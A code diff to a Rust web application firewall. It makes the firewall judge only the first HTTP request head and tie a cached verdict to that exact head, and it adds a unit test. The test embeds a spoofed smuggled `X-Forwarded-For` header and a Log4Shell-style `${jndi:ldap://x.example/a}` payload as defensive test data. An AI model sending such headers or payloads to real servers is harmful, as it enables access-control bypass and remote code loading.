@@ -13,10 +13,10 @@ use super::store::Ruleset;
 use super::waf::catalog::Action;
 use super::waf::{BodyOf, Checks, Finding, BODY_WINDOW};
 use super::Firewall;
-use crate::http_framing::request_line;
+use crate::http_framing::{first_head, request_line};
 use crate::http_requests::header_lines;
 use crate::mux::Transport;
-use crate::vhost::{head_len, VhostConfig};
+use crate::vhost::VhostConfig;
 
 /// An HTTP connection to one component.
 pub(crate) struct Visit {
@@ -32,8 +32,8 @@ pub(crate) struct Visit {
 struct State {
     /// The last request that was let in: asked about again when rules change.
     last: Option<Asked>,
-    /// It has been judged before its time, and is about to come by again.
-    ahead: Option<Admitted>,
+    /// A head judged before its time, that is about to come by again.
+    ahead: Option<(Box<[u8]>, Admitted)>,
 }
 
 /// What is left to look at of a request that was let in.
@@ -89,19 +89,20 @@ impl Asked {
     }
 }
 
-/// Ask about an HTTP connection whose `head` has just been read, when there is a
-/// firewall. The error is the status line of the answer.
+/// Ask about an HTTP connection, when there is a firewall. `read` is what has
+/// been read of it to have a head, and may go on after that. The error is the
+/// status line of the answer.
 pub(crate) fn admit(
     firewall: Option<&Arc<Firewall>>,
     target: Target,
     peer: SocketAddr,
     proxies: Option<&Arc<VhostConfig>>,
-    head: &[u8],
+    read: &[u8],
 ) -> Result<Option<Arc<Visit>>, &'static str> {
     let Some(firewall) = firewall else {
         return Ok(None);
     };
-    // Its gate reads the whole of this head, and sees this request again.
+    // Its gate reads it all, and sees this request again.
     let has_gate = matches!(target.kind, Kind::Vhost | Kind::Port);
     let visit = Visit {
         firewall: firewall.clone(),
@@ -110,9 +111,9 @@ pub(crate) fn admit(
         proxies: proxies.cloned(),
         state: Mutex::default(),
     };
-    if head_len(head).is_some() {
+    if let Some(head) = first_head(read) {
         let admitted = visit.request(head)?;
-        visit.state().ahead = has_gate.then_some(admitted);
+        visit.state().ahead = has_gate.then(|| (head.into(), admitted));
     } else if !has_gate && visit.has_rules() {
         // The part that is missing may say who the visitor is.
         return Err(status_line(431, None));
@@ -133,8 +134,9 @@ impl Visit {
     /// Judge a complete request head. The error is the status line of the
     /// answer.
     pub(crate) fn request(&self, head: &[u8]) -> Result<Admitted, &'static str> {
-        if let Some(admitted) = self.state().ahead.take() {
-            return Ok(admitted);
+        match self.state().ahead.take() {
+            Some((judged, admitted)) if *judged == *head => return Ok(admitted),
+            _ => {}
         }
         let (method, target) = request_line(head)
             .map(|line| (line.method, line.target))
@@ -424,6 +426,41 @@ mod tests {
             assert_eq!(answer(millis), expected, "{millis}");
         }
         assert_eq!(status_line(403, Some(Duration::ZERO)), "403 Forbidden");
+    }
+
+    /// What comes with the first head, a body or another request, says nothing
+    /// about it: not who the visitor is, nor what its headers are.
+    #[test]
+    fn a_head_is_judged_without_what_follows_it() {
+        let config = "base_domain: b.test\ntrusted_proxies: [10.0.0.1]";
+        let config = Arc::new(crate::vhost::parse_config(config).unwrap());
+        let dir = tempfile::tempdir().unwrap();
+        let rules = "allow: [5.5.5.5]\nwaf: {core: block, known-bad-inputs: block}";
+        let files = [("vhosts/app.yml", rules), ("admin.yml", "allow: [5.5.5.5]")];
+        let firewall = Arc::new(Firewall::still(dir.path(), &files));
+        for (kind, name) in [(Kind::Vhost, "app"), (Kind::Admin, "")] {
+            let ask = |who: &str, end: &str, rest: &str| {
+                let head = format!(
+                    "POST / HTTP/1.1\r\nHost: a\r\nUser-Agent: x\r\nContent-Length: 99\r\n\
+                     X-Forwarded-For: {who}{end}{rest}\r\n\r\n"
+                );
+                let (target, peer) = (Target::new(kind, name), "10.0.0.1:1".parse().unwrap());
+                let visit = admit(
+                    Some(&firewall),
+                    target,
+                    peer,
+                    Some(&config),
+                    head.as_bytes(),
+                );
+                visit.map(|_| ()).err()
+            };
+            for end in ["\r\n\r\n", "\n\n", "\n\r\n"] {
+                let pretends = "a=1\r\nX-Forwarded-For: 5.5.5.5";
+                assert_eq!(ask("6.6.6.6", end, pretends), Some("403 Forbidden"));
+                let attack = "a: ${jndi:ldap://x.example/a}\r\nX-Forwarded-For: 6.6.6.6";
+                assert_eq!(ask("5.5.5.5", end, attack), None, "{end:?}");
+            }
+        }
     }
 
     #[test]
